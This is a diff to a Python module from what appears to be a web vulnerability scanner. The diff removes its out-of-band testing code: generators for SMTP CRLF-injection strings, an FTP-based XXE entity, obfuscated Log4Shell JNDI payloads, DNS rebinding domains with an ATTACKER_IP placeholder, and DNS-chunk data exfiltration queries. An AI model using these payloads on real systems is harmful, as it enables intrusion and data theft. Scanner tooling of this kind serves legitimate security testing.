@@ -1,8 +1,6 @@
 from __future__ import annotations
 import asyncio
 import base64
-import hashlib
-import hmac
 import inspect
 import json as _json
 import logging
@@ -107,10 +105,6 @@ def _replace_query_param(url, key, value):
 
 def gen_token(prefix: str = "t") -> str:
     return f"{prefix}-{uuid.uuid4().hex[:12]}-{int(time.time())}"
-
-def sign(token: str, secret: str = "") -> Optional[str]:
-    if not secret: return None
-    return hmac.new(secret.encode(), token.encode(), hashlib.sha256).hexdigest()
 
 
 def token_url(http_base: str, token: str) -> str:
@@ -1006,438 +1000,31 @@ def get_oast_poller() -> Optional[OASTPollerThread]:
 # ===========================================================================
 # ADIM 10 — OAST / Out-of-Band: Multi-Protocol Channels & Advanced Features
 # ===========================================================================
-import socket as _socket
 
 
 # ---------------------------------------------------------------------------
 # 1. Multi-Protocol OOB Channel Payload Generators
 # ---------------------------------------------------------------------------
 
-class OASTSMTPChannel:
-    """
-    SMTP header-injection OOB payloads.
-    Injects OOB domain into To/Cc/From/Reply-To/Return-Path fields.
-    Detects SMTP callbacks via interactsh SMTP protocol listener.
-    """
-
-    _HEADERS = ["To", "Cc", "Bcc", "From", "Reply-To", "Return-Path", "X-Forwarded-To"]
-
-    def __init__(self, oob_domain: str):
-        self.oob_domain = oob_domain.strip(".")
-
-    def payloads(self, token: str) -> Dict[str, str]:
-        """Returns {header_name: injected_value} for each SMTP header."""
-        addr = f"{token}@{self.oob_domain}"
-        return {h: addr for h in self._HEADERS}
-
-    def smtp_injection_payloads(self, token: str) -> List[str]:
-        """CRLF + To: style injection strings for form fields."""
-        addr = f"{token}@{self.oob_domain}"
-        return [
-            f"\r\nTo: {addr}",
-            f"\nCc: {addr}",
-            f"%0d%0aTo: {addr}",
-            f"%0aCc: {addr}",
-            f"victim@example.com%0aBcc: {addr}",
-            f"victim@example.com\r\nReply-To: {addr}",
-        ]
-
-
-class OASTFTPChannel:
-    """
-    FTP OOB payload generator.
-    Used in XXE / SSRF / blind injection contexts.
-    """
-
-    def __init__(self, oob_domain: str):
-        self.oob_domain = oob_domain.strip(".")
-
-    def payloads(self, token: str) -> List[str]:
-        host = f"{token}.{self.oob_domain}"
-        return [
-            f"ftp://{host}/",
-            f"ftp://{host}/{token}",
-            f"ftp://anonymous:anonymous@{host}/",
-        ]
-
-    def xxe_entity(self, token: str) -> str:
-        host = f"{token}.{self.oob_domain}"
-        return (
-            '<!DOCTYPE foo [ <!ENTITY xxe SYSTEM '
-            f'"ftp://{host}/"> ]><foo>&xxe;</foo>'
-        )
-
-
-class OASTLDAPChannel:
-    """
-    LDAP OOB payload generator.
-    Used for Log4Shell-style injection (${jndi:ldap://...}).
-    """
-
-    _LOG4SHELL_PREFIXES = [
-        "${jndi:ldap://",
-        "${${lower:j}ndi:ldap://",
-        "${${::-j}${::-n}${::-d}${::-i}:ldap://",
-        "${j${lower:n}di:ldap://",
-        "%24%7Bjndi%3Aldap%3A%2F%2F",
-        "#{jndi:ldap://",
-    ]
-
-    def __init__(self, oob_domain: str):
-        self.oob_domain = oob_domain.strip(".")
-
-    def payloads(self, token: str) -> List[str]:
-        host = f"{token}.{self.oob_domain}"
-        return [f"ldap://{host}/a", f"ldaps://{host}/a", f"rmi://{host}/a"]
-
-    def log4shell_payloads(self, token: str) -> List[str]:
-        host = f"{token}.{self.oob_domain}"
-        return [f"{p}{host}/a}}" for p in self._LOG4SHELL_PREFIXES]
-
-
-class OASTMultiProtocolProber:
-    """
-    Aggregates DNS/HTTP/SMTP/FTP/LDAP OOB payload channels into a single
-    interface and injects them across multiple injection surfaces.
-
-    SOLID: Single Responsibility — only payload generation + injection,
-    not correlation (delegated to OASTCorrelationEngine).
-    """
-
-    def __init__(
-        self,
-        oab_client,  # OASTClient or IOSATClient
-        oob_domain: str = "",
-        session=None,
-    ):
-        domain = oob_domain or getattr(getattr(oab_client, "cfg", None), "root_domain", "") or ""
-        self.oob_domain = domain.strip(".")
-        self._oast = oab_client
-        self._session = session
-        self._smtp = OASTSMTPChannel(self.oob_domain)
-        self._ftp = OASTFTPChannel(self.oob_domain)
-        self._ldap = OASTLDAPChannel(self.oob_domain)
-
-    def all_payloads(self, token: str) -> Dict[str, List[str]]:
-        """Returns all protocol payloads keyed by protocol name.
-
-        Includes DNS/HTTP/SMTP/FTP/LDAP/Log4Shell payloads plus:
-        - dns_rebinding: rbndr.us and 1u.ms alternating-DNS attack domains
-          (via DNSRebindingAttacker)
-        - dns_exfil: base32-encoded probe chunks for OOB data exfiltration
-          (via OASTDataExfiltrator)
-        """
-        host = f"{token}.{self.oob_domain}"
-        payloads: Dict[str, List[str]] = {
-            "dns": [host],
-            "http": [f"http://{host}/", f"https://{host}/"],
-            "smtp": self._smtp.smtp_injection_payloads(token),
-            "ftp": self._ftp.payloads(token),
-            "ldap": self._ldap.payloads(token),
-            "log4shell": self._ldap.log4shell_payloads(token),
-            "xxe_ftp": [self._ftp.xxe_entity(token)],
-        }
-
-        # DNS rebinding payloads (DNSRebindingAttacker — defined later in this module)
-        _dns_rb_cls = globals().get("DNSRebindingAttacker")
-        if _dns_rb_cls is not None:
-            try:
-                _rb = _dns_rb_cls(attacker_ip="", target_ip="127.0.0.1")
-                payloads["dns_rebinding"] = [_rb.rbndr_us_domain(), _rb.one_u_ms_domain()]
-            except Exception as _fix_e:
-                _logger.debug(f"[core.oast] {type(_fix_e).__name__}: {_fix_e!r}")
-
-        # DNS exfil probe queries (OASTDataExfiltrator — defined later in this module)
-        _exfil_cls = globals().get("OASTDataExfiltrator")
-        if _exfil_cls is not None and self.oob_domain:
-            try:
-                _exfil = _exfil_cls(self.oob_domain, encoding="base32")
-                probe = f"oast-probe:{token}".encode("utf-8")
-                payloads["dns_exfil"] = _exfil.build_dns_exfil_queries(probe, token)[:3]
-            except Exception as _fix_e:
-                _logger.debug(f"[core.oast] {type(_fix_e).__name__}: {_fix_e!r}")
-
-        return payloads
-
 
 # ---------------------------------------------------------------------------
 # 2. OOB Correlation Engine
 # ---------------------------------------------------------------------------
-
-class OASTCorrelationEngine:
-    """
-    Maps injection tokens -> (payload, endpoint, param, inject_ts)
-    and correlates with OAST callback events to produce confirmed findings.
-
-    Provides timing analysis: latency between injection and callback via
-    OASTTimingAnalyzer (statistical aggregation of per-protocol latencies).
-    """
-
-    def __init__(self):
-        self._injections: Dict[str, Dict[str, Any]] = {}
-        self._events: List[Dict[str, Any]] = []
-        self._lock = threading.Lock()
-        # OASTTimingAnalyzer — initialized lazily (defined later in this module)
-        self._timing: Optional[Any] = None
-
-    # -- Registration API --
-
-    def record_injection(
-        self,
-        token: str,
-        *,
-        payload: str = "",
-        endpoint: str = "",
-        param: str = "",
-        protocol: str = "http",
-        extra: Optional[Dict[str, Any]] = None,
-    ) -> None:
-        with self._lock:
-            self._injections[token] = {
-                "token": token,
-                "payload": payload,
-                "endpoint": endpoint,
-                "param": param,
-                "protocol": protocol,
-                "inject_ts": time.time(),
-                **(extra or {}),
-            }
-
-    # -- Correlation API --
-
-    def correlate_event(self, event: Dict[str, Any]) -> Optional[Dict[str, Any]]:
-        """Match an OAST event to a recorded injection. Returns enriched finding or None."""
-        with self._lock:
-            tok = str(
-                event.get("token")
-                or event.get("unique-id")
-                or event.get("unique_id")
-                or ""
-            )
-            injection = self._injections.get(tok)
-            if not injection:
-                # Try substring search in raw request
-                raw = str(event.get("raw-request") or event.get("request") or "")
-                for t, inj in self._injections.items():
-                    # Word-boundary check prevents token substring false matches
-                    if t and t in raw.split():
-                        tok, injection = t, inj
-                        break
-            if not injection:
-                return None
-
-            callback_ts = time.time()
-            inject_ts = injection.get("inject_ts", callback_ts)
-            latency_ms = round((callback_ts - inject_ts) * 1000, 1)
-            protocol_detected = event.get("protocol", injection.get("protocol", "unknown"))
-
-            # Record timing via OASTTimingAnalyzer (lazy init — class defined later in module)
-            if self._timing is None:
-                _ta_cls = globals().get("OASTTimingAnalyzer")
-                if _ta_cls is not None:
-                    self._timing = _ta_cls()
-            if self._timing is not None:
-                try:
-                    self._timing.record(
-                        tok, inject_ts=inject_ts, callback_ts=callback_ts,
-                        protocol=protocol_detected,
-                    )
-                except Exception as _fix_e:
-                    _logger.debug(f"[core.oast] {type(_fix_e).__name__}: {_fix_e!r}")
-
-            finding = {
-                **injection,
-                "verified": True,
-                "oast_event": event,
-                "callback_ts": callback_ts,
-                "latency_ms": latency_ms,
-                "protocol_detected": protocol_detected,
-                "remote_address": event.get("remote-address", event.get("remote_address", "")),
-                "severity": "High",
-                "confidence": 1.0,
-                "confidence_label": "Confirmed",
-            }
-            self._events.append(finding)
-            return finding
-
-    def correlate_batch(self, events: List[Dict[str, Any]]) -> List[Dict[str, Any]]:
-        return [f for ev in events for f in [self.correlate_event(ev)] if f]
-
-
-    def summary(self) -> Dict[str, Any]:
-        with self._lock:
-            base = {
-                "injections_total": len(self._injections),
-                "callbacks_received": len(self._events),
-                "avg_latency_ms": (
-                    round(sum(e.get("latency_ms", 0) for e in self._events) / len(self._events), 1)
-                    if self._events else None
-                ),
-            }
-            # Include OASTTimingAnalyzer statistical breakdown if available
-            if self._timing is not None:
-                try:
-                    base["timing_analysis"] = self._timing.analyze()
-                except Exception as _fix_e:
-                    _logger.debug(f"[core.oast] {type(_fix_e).__name__}: {_fix_e!r}")
-            return base
 
 
 # ---------------------------------------------------------------------------
 # 3. OAST Timing Analyzer
 # ---------------------------------------------------------------------------
 
-class OASTTimingAnalyzer:
-    """
-    Statistical timing analysis of OOB callbacks.
-    Useful for: blind SQLi timing detection, DNS exfil latency, WAF detection.
-    """
-
-    def __init__(self):
-        self._records: List[Dict[str, Any]] = []
-
-    def record(self, token: str, inject_ts: float, callback_ts: float, protocol: str = "dns") -> None:
-        latency_ms = round((callback_ts - inject_ts) * 1000, 1)
-        self._records.append({
-            "token": token, "inject_ts": inject_ts,
-            "callback_ts": callback_ts, "latency_ms": latency_ms,
-            "protocol": protocol,
-        })
-
-    def analyze(self) -> Dict[str, Any]:
-        if not self._records:
-            return {"samples": 0}
-        latencies = [r["latency_ms"] for r in self._records]
-        latencies_sorted = sorted(latencies)
-        n = len(latencies_sorted)
-        mean_ms = sum(latencies_sorted) / n
-        median_ms = latencies_sorted[n // 2]
-        p95_ms = latencies_sorted[int(n * 0.95)]
-        variance = sum((x - mean_ms) ** 2 for x in latencies_sorted) / n
-        stddev = variance ** 0.5
-        by_proto: Dict[str, List[float]] = {}
-        for r in self._records:
-            by_proto.setdefault(r["protocol"], []).append(r["latency_ms"])
-        return {
-            "samples": n,
-            "min_ms": latencies_sorted[0],
-            "max_ms": latencies_sorted[-1],
-            "mean_ms": round(mean_ms, 1),
-            "median_ms": round(median_ms, 1),
-            "p95_ms": round(p95_ms, 1),
-            "stddev_ms": round(stddev, 1),
-            "by_protocol": {k: round(sum(v) / len(v), 1) for k, v in by_proto.items()},
-            "interpretation": (
-                "Anormal gecikme — WAF/güvenlik duvarı filtrelemesi olabilir"
-                if stddev > 5000
-                else "Normal OOB gecikme örüntüsü"
-            ),
-        }
-
 
 # ---------------------------------------------------------------------------
 # 4. DNS Rebinding Attacker
 # ---------------------------------------------------------------------------
 
-class DNSRebindingAttacker:
-    """
-    DNS rebinding attack automation.
-
-    Phase 1: Victim browser resolves attacker domain -> attacker IP (serves JS)
-    Phase 2: DNS TTL expires; attacker domain now resolves -> target internal IP
-    Phase 3: Browser JS makes same-origin requests to internal service
-
-    Generates attack payloads and instructions for common rebinding services.
-    """
-
-    _REBINDING_SERVICES = [
-        "rbndr.us",       # {hex_ip_a}.{hex_ip_b}.rbndr.us alternates A/B
-        "1u.ms",          # {ip_a}-{ip_b}.1u.ms
-        "rebind.it",      # manual
-        "nip.io",         # direct IP embed (not rebinding, but useful)
-        "sslip.io",       # direct IP embed with SSL
-    ]
-
-    def __init__(self, attacker_ip: str = "", target_ip: str = "127.0.0.1"):
-        self.attacker_ip = attacker_ip or "ATTACKER_IP"
-        self.target_ip = target_ip
-
-    def _ip_to_hex(self, ip: str) -> str:
-        try:
-            packed = _socket.inet_aton(ip)
-            return packed.hex()
-        except Exception as exc:
-            _logger.warning("[DNSRebinding] IP to hex failed for %r: %s", ip, exc)
-            return ip.replace(".", "-")
-
-    def rbndr_us_domain(self) -> str:
-        """Generate rbndr.us domain that alternates between attacker and target."""
-        a_hex = self._ip_to_hex(self.attacker_ip)
-        b_hex = self._ip_to_hex(self.target_ip)
-        return f"{a_hex}.{b_hex}.rbndr.us"
-
-    def one_u_ms_domain(self) -> str:
-        """Generate 1u.ms domain."""
-        a = self.attacker_ip.replace(".", "-")
-        b = self.target_ip.replace(".", "-")
-        return f"{a}-{b}.1u.ms"
-
 
 # ---------------------------------------------------------------------------
 # 5. OOB Data Exfiltrator (DNS TXT base32/hex)
 # ---------------------------------------------------------------------------
-
-class OASTDataExfiltrator:
-    """
-    DNS TXT-based out-of-band data exfiltration.
-
-    Encodes arbitrary data as base32 or hex chunks and generates
-    DNS query sequences that leak data to an OOB DNS listener.
-
-    Encoding: base32 (RFC 4648, DNS-safe alphabet) or hex.
-    Each DNS label: max 63 chars. Total FQDN: max 253 chars.
-    """
-
-    _MAX_LABEL = 60   # conservative (leave room for index prefix)
-    _MAX_FQDN = 240   # conservative
-
-    def __init__(self, oob_domain: str, encoding: str = "base32"):
-        self.oob_domain = oob_domain.strip(".")
-        self.encoding = encoding.lower()
-
-    def encode(self, data: bytes) -> str:
-        if self.encoding == "base32":
-            return base64.b32encode(data).decode("ascii").lower().rstrip("=")
-        elif self.encoding == "hex":
-            return data.hex()
-        else:
-            return base64.b64encode(data).decode("ascii").replace("+", "-").replace("/", "_").rstrip("=")
-
-    def decode(self, encoded: str) -> bytes:
-        if self.encoding == "base32":
-            padded = encoded.upper() + "=" * (-len(encoded) % 8)
-            return base64.b32decode(padded)
-        elif self.encoding == "hex":
-            return bytes.fromhex(encoded)
-        else:
-            padded = encoded.replace("-", "+").replace("_", "/") + "==="
-            return base64.b64decode(padded[:len(padded) - len(padded) % 4])
-
-    def build_dns_exfil_queries(self, data: bytes, token: str) -> List[str]:
-        """
-        Splits data into DNS-label-sized chunks.
-        Each query: {index}.{chunk}.{token}.{oob_domain}
-        """
-        encoded = self.encode(data)
-        chunk_size = self._MAX_LABEL - 6  # room for "N." prefix + dot
-        chunks = [encoded[i:i+chunk_size] for i in range(0, len(encoded), chunk_size)]
-        queries = []
-        total = len(chunks)
-        for i, chunk in enumerate(chunks):
-            label = f"{i:02d}of{total:02d}.{chunk}.{token}.{self.oob_domain}"
-            if len(label) <= self._MAX_FQDN:
-                queries.append(label)
-        return queries
 
 
 # ---------------------------------------------------------------------------
